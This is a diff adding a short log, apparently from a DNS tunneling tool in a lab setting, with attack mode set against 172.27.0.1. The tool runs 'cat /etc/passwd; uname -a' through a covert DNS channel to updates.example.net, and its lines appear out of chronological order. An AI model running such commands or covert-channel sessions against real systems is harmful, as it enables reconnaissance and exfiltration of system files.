@@ -1,0 +1,27 @@
+victim=172.27.0.1 mode=attack-plain
+[[ WARNING ]] :: Starting: /bin/sh -c 'sh -c 'cat /etc/passwd; uname -a; sleep 25''
+[[ WARNING ]] :: Started: sh -c 'cat /etc/passwd; uname -a; sleep 25' (pid: 14)
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ ERROR ]] :: DNS: RCODE_NAME_ERROR
+[[ WARNING ]] :: exec driver shut down; killing process 14
+[[ FATAL ]] :: There are no active sessions left! Goodbye!
+[[ WARNING ]] :: Terminating
+Creating DNS driver:
+ domain = updates.example.net
+ host   = 0.0.0.0
+ port   = 53
+ type   = TXT,CNAME,MX
+ server = 172.27.0.1
+Creating a exec('sh -c 'cat /etc/passwd; uname -a; sleep 25'') session!
+Session established!
